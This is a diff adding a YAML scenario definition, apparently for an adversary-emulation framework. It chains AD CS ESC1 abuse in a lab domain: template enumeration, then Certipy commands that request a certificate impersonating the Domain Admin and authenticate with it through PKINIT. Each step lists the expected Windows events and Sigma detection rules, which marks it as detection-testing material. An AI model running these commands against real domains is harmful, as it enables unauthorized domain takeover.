@@ -1,0 +1,54 @@
+# NEXUS scenario definition — "ADCS Misconfiguration to Domain Compromise"
+#
+# Smaller, focused campaign targeting a vulnerable AD Certificate Services
+# template (ESC1-style: enrollee-supplied SAN + client auth EKU) to forge a
+# certificate for a Domain Admin and authenticate as them.
+
+scenario_id: adcs_esc
+name: "ADCS Misconfiguration to Domain Compromise (ESC1)"
+description: >
+  Enumerates AD CS certificate templates, identifies an ESC1-vulnerable
+  template (enrollee supplies subjectAltName, client auth EKU, low-priv
+  enroll rights), requests a certificate impersonating a Domain Admin, and
+  authenticates with it via PKINIT.
+assumed_breach_host: ws01.corp.nexuslab.local
+tags: ["active-directory", "adcs", "privilege-escalation", "certificate-abuse"]
+
+steps:
+  - step_id: enumerate-templates
+    name: "Enumerate AD CS certificate templates"
+    technique_id: T1649
+    tactic: credential-access
+    executor: caldera
+    target_host: ws01.corp.nexuslab.local
+    ability_ref: "caldera-ability-certipy-find"
+    description: "Run Certipy/Certify-style enumeration for ESC1/ESC8-vulnerable templates."
+    telemetry_expectation:
+      event_sources: ["security:4886", "security:4887"]
+      sigma_rule_ids: ["win_adcs_template_enum"]
+
+  - step_id: request-forged-cert
+    name: "Request a certificate impersonating a Domain Admin (ESC1)"
+    technique_id: T1649
+    tactic: privilege-escalation
+    executor: impacket
+    target_host: ws01.corp.nexuslab.local
+    command: "certipy req -u {{user}}@corp.nexuslab.local -p {{password}} -ca CORP-CA -template VulnerableWebAuth -upn administrator@corp.nexuslab.local"
+    depends_on: [enumerate-templates]
+    telemetry_expectation:
+      event_sources: ["security:4887"]
+      sigma_rule_ids: ["win_adcs_esc1_san_mismatch"]
+      expected_log_fields: {requested_upn: "administrator@corp.nexuslab.local"}
+
+  - step_id: pkinit-auth
+    name: "Authenticate via PKINIT using the forged certificate"
+    technique_id: T1550.003
+    tactic: defense-evasion
+    executor: impacket
+    target_host: dc01.corp.nexuslab.local
+    command: "certipy auth -pfx administrator.pfx -dc-ip {{dc_ip}}"
+    depends_on: [request-forged-cert]
+    telemetry_expectation:
+      event_sources: ["security:4768"]
+      sigma_rule_ids: ["win_pkinit_certificate_logon_anomaly"]
+      notes: "TGT request using certificate-based pre-auth (PA-PK-AS-REQ) for a privileged UPN."
